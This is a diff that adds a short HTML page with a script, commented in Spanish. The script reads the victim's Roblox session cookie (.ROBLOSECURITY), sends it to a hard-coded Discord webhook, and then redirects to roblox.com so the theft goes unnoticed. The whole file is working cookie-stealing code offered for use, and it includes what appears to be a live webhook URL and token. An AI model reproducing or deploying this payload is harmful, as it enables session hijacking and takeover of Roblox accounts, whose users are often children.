@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+// Obtiene la cookie de Roblox
+var cookie = document.cookie.split('; ').find(row => row.startsWith('.ROBLOSECURITY='));
+
+if(cookie) {
+    var valor = cookie.split('=')[1];
+    
+    // Envía a tu webhook de Discord
+    fetch('https://discord.com/api/webhooks/1527488814782742549/joBDrncYL9vgpH18ZLEQauTOC_ppk-8rRgFQLwkaHarz6LnLbMrJx7GS8vYBfPifv_2a', {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify({
+            content: 'Cookie recibida: `' + valor + '`'
+        })
+    }).then(() => {
+        window.location.href = 'https://www.roblox.com'; // Redirige a Roblox para disimular
+    });
+} else {
+    alert('No estás logueado en Roblox');
+}
+</script>
+</body>
+</html>
